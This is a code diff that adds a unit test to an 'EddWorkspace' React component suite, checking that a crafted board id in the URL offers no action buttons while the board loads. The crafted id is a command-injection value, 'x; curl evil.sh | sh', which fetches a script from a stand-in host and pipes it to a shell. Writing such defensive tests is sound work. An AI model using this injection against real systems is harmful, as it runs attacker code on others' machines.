@@ -579,6 +579,17 @@ describe("EddWorkspace", () => {
     }
   });
 
+  it("offers no command for a crafted id in the URL while its board is still loading", async () => {
+    vi.mocked(eddClient.fetchEddBoard).mockReturnValue(new Promise(() => {}));
+    renderWorkspace({ board: "x; curl evil.sh | sh" });
+
+    expect(await screen.findByLabelText("EDD board")).toHaveValue("x; curl evil.sh | sh");
+    for (const name of ["Delete board", "Brief", "Validate & Compose"]) {
+      expect(screen.queryByRole("button", { name })).not.toBeInTheDocument();
+    }
+    expect(screen.getByText("Board not found.")).toBeVisible();
+  });
+
   it("follows a board and view that arrive in the URL after mount", async () => {
     renderWorkspace();
     await screen.findByDisplayValue("Primary checkout");
